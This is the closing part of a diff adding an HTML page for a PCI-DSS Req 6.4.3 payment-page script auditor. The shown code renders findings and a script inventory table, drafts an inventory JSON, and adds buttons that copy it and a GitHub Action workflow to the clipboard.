+        <div class="kpi"><div class="v" style="color:#fda4af">${counts.CRITICAL}</div><div class="k">Critical</div></div>
+        <div class="kpi"><div class="v" style="color:#fcd34d">${counts.HIGH}</div><div class="k">High</div></div>
+        <div class="kpi"><div class="v" style="color:#7dd3fc">${counts.MEDIUM}</div><div class="k">Medium</div></div>`;
+
+      const listEl = document.getElementById('findingsList');
+      listEl.innerHTML = findings.length
+        ? findings.map((f) => `
+            <li>
+              <div><span class="sev ${f.severity}">${f.severity}</span><strong>${esc(f.rule)}</strong> &mdash; ${esc(f.title)}</div>
+              <div style="color:var(--muted);margin-top:4px;font-size:12px;">${esc(f.fix)}</div>
+            </li>`).join('')
+        : '<li><span class="sev INFO">PASS</span><strong>All checked Req 6.4.3 / CSP rules passed!</strong></li>';
+
+      document.getElementById('scriptTableBody').innerHTML = inventoryScripts.length
+        ? inventoryScripts.map((s) => `
+            <tr>
+              <td class="mono">${esc(s.id)}</td>
+              <td class="mono">${esc(s.kind)}</td>
+              <td class="mono">${esc(s.src)}</td>
+              <td class="mono">${esc(s.integrity_method)}</td>
+              <td><span class="sev ${s.status === 'PASS' ? 'INFO' : s.status === 'WARN' ? 'HIGH' : 'CRITICAL'}">${esc(s.status)}</span></td>
+            </tr>`).join('')
+        : '<tr><td colspan="5" style="color:var(--muted);">No executable scripts detected.</td></tr>';
+
+      const draftInv = {
+        schema: 'paypage-guard/inventory/v1',
+        pciStandard: 'PCI-DSS v4.0.1 Req 6.4.3',
+        generatedAt: new Date().toISOString().slice(0, 10),
+        scripts: inventoryScripts.map(({ status, ...rest }) => ({
+          ...rest,
+          authorized_by: 'security-lead@your-company.com',
+          review_due_date: '2027-06-30'
+        }))
+      };
+      lastInventoryJson = JSON.stringify(draftInv, null, 2);
+      document.getElementById('invPreview').textContent = lastInventoryJson;
+    }
+
+    function loadSample(name) {
+      const s = SAMPLES[name] || SAMPLES.vulnerable;
+      document.getElementById('inpHtml').value = s.html;
+      document.getElementById('inpCsp').value = s.csp;
+      document.getElementById('inpAllow').value = s.allow;
+      runAudit();
+    }
+
+    document.querySelectorAll('[data-sample]').forEach((b) => {
+      b.addEventListener('click', () => loadSample(b.dataset.sample));
+    });
+    document.getElementById('btnAudit').addEventListener('click', runAudit);
+    ['inpHtml', 'inpCsp', 'inpAllow'].forEach((id) => {
+      document.getElementById(id).addEventListener('input', runAudit);
+    });
+
+    document.getElementById('btnCopyInv').addEventListener('click', async () => {
+      const btn = document.getElementById('btnCopyInv');
+      try {
+        await navigator.clipboard.writeText(lastInventoryJson);
+        btn.textContent = '✓ Copied .pci-script-inventory.json';
+      } catch {
+        btn.textContent = 'Select JSON below to copy';
+      }
+      setTimeout(() => { btn.textContent = 'Copy Draft .pci-script-inventory.json'; }, 2000);
+    });
+
+    document.getElementById('btnCopyYaml').addEventListener('click', async () => {
+      const btn = document.getElementById('btnCopyYaml');
+      try {
+        await navigator.clipboard.writeText(WORKFLOW_YAML);
+        btn.textContent = '✓ Copied paypage-guard.yml!';
+      } catch {
+        btn.textContent = 'Clipboard unavailable';
+      }
+      setTimeout(() => { btn.textContent = 'Copy GitHub Action Workflow YAML'; }, 2000);
+    });
+
+    loadSample('vulnerable');
+  </script>
+</body>
+</html>
